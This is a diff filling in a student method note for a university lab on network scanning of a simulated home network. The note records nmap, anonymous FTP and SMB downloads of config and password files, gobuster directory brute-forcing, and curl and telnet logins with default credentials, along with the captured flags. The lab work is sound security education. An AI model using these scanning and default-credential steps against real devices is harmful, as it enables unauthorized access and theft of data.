@@ -646,6 +646,9 @@ SMTP does not check that the sender may use the domain in `From:`.
 # Lab 7 - Method Note
 # Method Note — Lab \7: \Network Scanning
 
+# Lab 7 - Method Note
+# Method Note — Lab \7: \Network Scanning
+
 <!--
 HOW TO USE THIS TEMPLATE
   - Replace every <angle-bracket> placeholder.
@@ -657,7 +660,7 @@ HOW TO USE THIS TEMPLATE
 **Course:** T-401-ICYB — Introduction to Cyber Security
 **Lab:** \7 — \Network Scanning
 **Seed:** \<your seed>
-**Group members:** \<Name 1 (id)>, \<Name 2 (id)>, \<Name 3 (id)>, \<Name 4 (id)>
+**Group members:** \olis25, \bjarkii20, \thorbjorg25, \massimiliano26
 
 ---
 
@@ -684,8 +687,17 @@ Add or remove rows as needed. "Vulnerability" is often N/A for tooling labs
 | 4 | `ftp 10.137.0.12 21` | `connects to an open port with file transfer protocol` | `Saw that a port was open with file transfer` | `no authentication required` |
 | 5 | `ftp> get router_config_backup.txt` | `transfer a file from the guest to the host` | `Saw a juicy file name and I wanted to read its inputs (with flag)` | `no password protection or security on router_config_back file` |
 | 6 | `curl -u admin:12345 http://10.137.0.11/live/` | `connect to a http server with credentials on a specific ip address` | `with a commonly used password it revealed the flag` | `commonly used password exploited` |
-| 7 | `` | `` | `` | `` |
-| 4 | `` | `` | `` | `` |  
+| 7 | `smbclient -L //10.137.0.12 -N` | `Connects to the server with smb with the list flag to see the list` | `To see the list of available files on the server` | `no authentication on the smb connection` |
+| 8 | `smb: \private\> get passwords.txt` | `download the smb file over to the host` | `get the passwords file` | `N/A` |
+| 9 | `cat passwords.txt` | `read the passwords file from host` | `shows the input of the password.txt` | `N/A` |
+| 10 | `gobuster dir -u http://10.137.0.13/api/ -w /usr/share/dirb/wordlists/common.txt -x json` | `uses the common.txt file provided to search for hidden files under a directory with json format` | `Was trying different file formats on /api/` | `Showed a hidden file that shouldn't have been found` |
+| 11 | `curl http://10.137.0.13/api/config.json` | `connect via HTTP to a hidden file` | `to see the hidden file content` | `N/A` |
+| 12 | `curl -s http://10.137.0.10:8200/rootDesc.xml` | `After using gobuster with .xml connected to a rootDesc.xml via http` | `it revealves the contents of a hidden file` | `N/A` |
+| 13 | `telnet 10.137.0.1` | `access the broadcast console with telnet` | `noticed that the broadcast contained a console, wanted to try accessing it with telnet` | `with a common username /password admin:admin got access to the flag` |
+| 14 | `gobuster dir -u http://10.137.0.1/ -w /usr/share/dirb/wordlists/common.txt -x cfg` | `utilizes the gobuster on the common.txt file to find file type cfg` | `revealed a hidden file backup.cfg` | `gobuster revealing hidden files` |
+| 15 | `curl -i -s http://10.137.0.11/system.ini` | `connect to the hidden file with http` | `to see the content of the hidden file` | `being able to connect without authentication` |
+| 16 | `gobuster dir -u http://10.137.0.10/settings/ -w /usr/share/dirb/wordlists/common.txt -x ini,cfg,conf,txt,json,xml,bak,log` | `bruteforce on hidden file types with gobuster` | `revealed a hidden file .conf` | `N/A` |
+| 17 | `curl -i -s http://10.137.0.10/settings/system.conf` | `connects to the hidden file with HTTP` | `to view the contents of the hidden file` | `No authentication required`|
 
 ## 3. Reproduce it
 <!--
@@ -693,21 +705,24 @@ A short, ordered list (or a small script) that a TA could follow to reproduce
 your result from the downloaded artifact. Keep it copy-pasteable.
 -->
 ```bash
-# nmap -sn 10.137.0.0/28
-# nmap -sV -p- 10.137.0.10
-# nmap -sV -p- 10.137.0.11
-# 
-# <step 3>
-```
-
-## 4. Notes / what tripped you up (optional)
-<!-- Anything worth recording: a dead end, a gotcha, a tool you learned. -->
-\<optional>
-
-
----
-
-## Results from commands
+# mosquitto_sub -h 10.137.0.13 -p 1883 -t "#"
+# ftp 10.137.0.12 21
+# get router_config_backup.txt
+# exit
+# cat router_config_backup.txt
+# curl -u admin:12345 http://10.137.0.11/live/
+# smbclient //10.137.0.12/family_docs -N
+# cd ./private
+# get passwords.txt
+# exit
+# cat passwords.txt
+# curl http://10.137.0.13/api/config.json
+# curl -s http://10.137.0.10:8200/rootDesc.xml
+# Telnet 10.137.0.1
+# username: admin, password: admin
+# curl -i -s http://10.137.0.11/system.ini
+# curl -i -s http://10.137.0.10/settings/system.conf
+```## Results from commands
 
 ### nmap -sn 10.137.0.0/28
 ```Find which addresses are alive on the server```
@@ -800,11 +815,6 @@ locked
 * This connects to an MQTT broker
 * * MQTT broker: is a central service that receives messages from sending devices and routes them to the right receiving devices over the MQTT protocol
 
-## ftp 10.137.0.13 21
-* Tried to connect to the SSH ip address on port 21
-* connection refused
-* **wrong ip address**
-
 ## ftp 10.137.0.12 21
 * username: anonymous
 
@@ -829,32 +839,6 @@ local: router_config_backup.txt remote: router_config_backup.txt
 150 Opening BINARY mode data connection for router_config_backup.txt (165 bytes).
 100% |*******************************************|   165      266.33 KiB/s    00:00 ETA
 
-## curl http://10.137.0.11/live/
-<html>
-<head><title>401 Authorization Required</title></head>
-<body>
-<center><h1>401 Authorization Required</h1></center>
-<hr><center>nginx</center>
-</body>
-</html>
-
-## curl -u admin:admin http://10.137.0.11
-<!DOCTYPE html>
-<html><head><title>IPCam :: FrontDoor</title></head>
-<body style="font-family:sans-serif">
-<h2>HydraCam HD-720 IP Camera</h2>
-<p>Firmware: GoAhead-Webs 2.5 &nbsp; Location: Front Door &nbsp; Gateway: 10.137.0.1</p>
-<p>Live view requires authentication: <a href="/live/">/live/</a></p>
-</body></html>
-
-## curl -u admin:admin http://10.137.0.11/live
-<html>
-<head><title>301 Moved Permanently</title></head>
-<body>
-<center><h1>301 Moved Permanently</h1></center>
-<hr><center>nginx</center>
-</body>
-</html>
 
 ## curl -u admin:12345 http://10.137.0.11/live/
 <!DOCTYPE html>
@@ -864,25 +848,6 @@ local: router_config_backup.txt remote: router_config_backup.txt
 <p>Stream: rtsp://10.137.0.11:554/stream1</p>
 <!-- admin console token: L7FLAG{d3fault_c4m_adm1n_12345} -->
 </body></html>
-
-## curl http://10.137.0.10
-<!DOCTYPE html>
-<html><head><title>LivingRoom-TV :: Settings</title></head>
-<body style="font-family:sans-serif">
-<h2>LivingRoom Smart TV</h2>
-<p>Model: VuTech VT-550 &nbsp; Software: 2.3.1 &nbsp; Gateway: 10.137.0.1 (HomeGate 2000)</p>
-<p>DLNA media sharing: <b>enabled</b> (port 8200)</p>
-<p><a href="/settings/">Advanced Settings</a></p>
-</body></html>
-
-## curl -u admin:admin123456789 http://10.137.0.10/settings/
-<html>
-<head><title>403 Forbidden</title></head>
-<body>
-<center><h1>403 Forbidden</h1></center>
-<hr><center>nginx</center>
-</body>
-</html>
 
 ## smbclient -L //10.137.0.12 -N
 
@@ -952,4 +917,32 @@ Finished
   "api_version": "1.4.2",
   "debug_key": "L7FLAG{sm4rt_hub_ap1_c0nf1g}"
 }
+
+## curl -s http://10.137.0.10:8200/rootDesc.xml
+* For flag
+
+## telnet 10.137.0.1
+* admin / admin login
+flag L7FLAG{telnet_d3fault_adm1n_pwn}
+
+10.137.0.11 (frontdoor-cam — IP Camera)
+
+10.137.0.12 (home-nas — Network Storage)
+
+10.137.0.13 (home-hub — Automation Hub)
+
+10.137.0.10 (livingroom-tv — the MiniDLNA / SSH host you already found)
+
+
+## gobuster dir -u http://10.137.0.1/ -w /usr/share/dirb/wordlists/common.txt -x cfg
+
+## curl -i -s http://10.137.0.1/backup.cfg
+
+## gobuster dir -u http://10.137.0.11/ -w /usr/share/dirb/wordlists/common.txt -x ini
+
+## curl -i -s http://10.137.0.11/system.ini
+
+## 
+
+
 
